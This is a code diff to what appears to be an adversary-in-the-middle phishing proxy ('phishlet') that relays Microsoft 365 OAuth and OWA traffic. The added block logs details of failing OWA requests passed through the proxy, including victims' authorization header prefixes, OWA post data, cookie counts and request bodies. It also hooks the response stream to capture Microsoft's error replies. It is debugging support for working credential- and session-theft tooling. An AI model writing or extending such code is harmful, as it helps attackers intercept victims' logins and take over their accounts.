@@ -2836,6 +2836,33 @@ class ProxyServer {
   relay(upRes, res, record, ctx, reqBody) {
     const { phishlet, origHost, host } = ctx;
     const dbgTok = ctx && ctx.path && ctx.path.indexOf('/oauth2/v2.0/token') !== -1;
+    // Temporary/handy: an OWA service action that 500s is impossible to judge
+    // from the status alone (is it us or Microsoft?). One line per action.
+    const dbgOwa = ctx && /\/owa\/service\.svc/.test(String(ctx.path || '')) && upRes.statusCode >= 400;
+    if (dbgOwa) {
+      const rh = (ctx.req && ctx.req.headers) || {};
+      try {
+        process.stderr.write('OWAREQ ' + upRes.statusCode + ' ' + String(ctx.req && ctx.req.method) + ' ' +
+          String(ctx.path).slice(0, 120) +
+          ' auth=' + String(rh.authorization || '-').slice(0, 12) +
+          ' act=' + String(rh['x-owa-actionname'] || '-') +
+          ' ct=' + String(rh['content-type'] || '-') +
+          ' upd=' + String(rh['x-owa-urlpostdata'] || '-').slice(0, 300) +
+          ' ck=' + String(rh.cookie || '').split(/;\s*/).length +
+          ' body=' + String(Buffer.isBuffer(reqBody) ? reqBody.toString('utf8') : reqBody || '').slice(0, 260) + '\n');
+        if (upRes.statusCode >= 400) {
+          const chunks = [];
+          const w = res.write.bind(res);
+          res.write = (c, ...rest) => { try { if (ArrayBuffer.isView(c)) chunks.push(Buffer.from(c)); } catch (e) { /* */ } return w(c, ...rest); };
+          const e = res.end.bind(res);
+          res.end = (c, ...rest) => {
+            try { if (c && ArrayBuffer.isView(c)) chunks.push(Buffer.from(c)); } catch (err) { /* */ }
+            try { process.stderr.write('OWARES ' + upRes.statusCode + ' ' + Buffer.concat(chunks).toString('utf8').slice(0, 400) + '\n'); } catch (err) { /* */ }
+            return e(c, ...rest);
+          };
+        }
+      } catch (e) { /* */ }
+    }
     const dbgAd = /aadcdn/i.test(String(host || ''));
     if (dbgAd) {
       try {
